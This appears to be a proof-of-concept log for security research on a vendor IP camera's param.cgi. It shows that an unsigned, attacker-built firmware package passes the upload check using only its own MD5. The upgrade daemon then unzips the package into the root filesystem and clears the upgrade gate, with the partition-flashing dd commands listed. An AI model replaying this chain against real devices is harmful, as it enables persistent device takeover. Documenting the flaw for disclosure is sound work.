@@ -1,0 +1,67 @@
+# B05-08 Level-2 PoC - unmodified vendor param.cgi under qemu-arm version 10.2.1 (Debian 1:10.2.1+ds-1ubuntu3.3) in a bwrap jail
+# date: 2026-12-29 05:34:27 +0800   param.cgi sha256: 50674c401485a7ed3f670d456fff7f215f9224ea70d9b6499d95c070bcf53975
+# attacker-built unsigned package: V60SS_F63.HI_V9.1.44_poc.img (955 bytes), its own Content-MD5 = 55b2198e917b45feef95a29259318641
+
+== 1. upload with a WRONG Content-MD5 (000...000) ==
+$ param.cgi < body_bad.bin   # multipart: Content-MD5=000...000 ; filename=V60SS_F63.HI_V9.1.44_poc.img
+exit 0
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+Cache-Control: no-cache
+Pragma: no-cache
+Content-Length: 70
+
+{"Response":{"Result":"Failed","Msg":"Content-MD5 String Miss Match"}}
+-- same sandbox, after return: ls -l /userdata /dev/mtd_upgrade
+total 0
+ls: cannot access '/dev/mtd_upgrade': No such file or directory
+
+== 2. upload of the UNSIGNED attacker package with its own (correct) Content-MD5 ==
+$ param.cgi < body_ok.bin    # multipart: Content-MD5=55b2198e917b45feef95a29259318641 ; filename=V60SS_F63.HI_V9.1.44_poc.img
+exit 0
+HTTP/1.1 200 OK
+Content-Type: text/html;charset=utf-8
+Cache-Control: no-cache
+Pragma: no-cache
+Content-Length: 33
+
+{"Response":{"Result":"Success"}}
+-- same sandbox, after return: ls -l /userdata /dev/mtd_upgrade /dev/onvif_upgrade_flag ; md5sum
+-rw------- 1 1000 100 0 Dec 28 21:34 /dev/mtd_upgrade
+-rw------- 1 1000 100 0 Dec 28 21:34 /dev/onvif_upgrade_flag
+
+/userdata:
+total 1
+-rw------- 1 1000 100 955 Dec 28 21:34 V60SS_F63.HI_V9.1.44_poc.img
+55b2198e917b45feef95a29259318641  /userdata/V60SS_F63.HI_V9.1.44_poc.img
+uid 1000
+
+== 3. what the vendor `upgrade` daemon does when it sees /dev/mtd_upgrade ==
+# upgrade.c mtd_upgrade_func -> emmc_upgrade_NT98530: execl("/usr/bin/unzip","unzip","-o",pkg,"-d","/")
+$ unzip -o /userdata/V60SS_F63.HI_V9.1.44_poc.img -d /      # vendor busybox unzip, as the daemon invokes it
+Archive:  /userdata/V60SS_F63.HI_V9.1.44_poc.img
+  inflating: dev/MBOOT
+  inflating: dev/RECOVER
+  inflating: dev/rootfs-recovery.img_s
+  inflating: dev/compatible_version_flag
+  inflating: userdata/upgrade.img
+  inflating: etc/poc_marker_B05-08
+exit 0
+-- files now present in / (live rootfs) and /dev:
+-rw------- 1 1000 100 48 Dec 28 21:34 /dev/MBOOT
+-rw------- 1 1000 100 60 Dec 28 21:34 /dev/RECOVER
+-rw------- 1 1000 100  0 Dec 28 21:34 /dev/compatible_version_flag
+-rw------- 1 1000 100 48 Dec 28 21:34 /dev/rootfs-recovery.img_s
+-rw------- 1 1000 100 57 Dec 28 21:34 /etc/poc_marker_B05-08
+-rw------- 1 1000 100 38 Dec 28 21:34 /userdata/upgrade.img
+-- cat /dev/MBOOT:
+B05-08 PoC: attacker-controlled IPL placeholder
+
+== 4. the gate the daemon runs before flashing (check_allow_upgrade.sh mode 4) ==
+upgrade mode: 4
+Upgrade firmware name: V60SS_F63.HI_V9.1.44_poc.img
+compatible_version_flag exist,upgrade!
+check_allow_upgrade.sh exit 1   (1 = upgrade allowed)
+# next in the daemon: dd if=/dev/MBOOT of=/dev/mmcblk0boot0, dd if=/dev/RECOVER of=/dev/mmcblk0p4,
+#   dd if=/dev/rootfs-recovery.img_s of=/dev/mmcblk0p5, fw_setenv upgrade 1, sync && reboot - no eMMC is
+#   attached to this jail, so these writes are not executed here (see README).
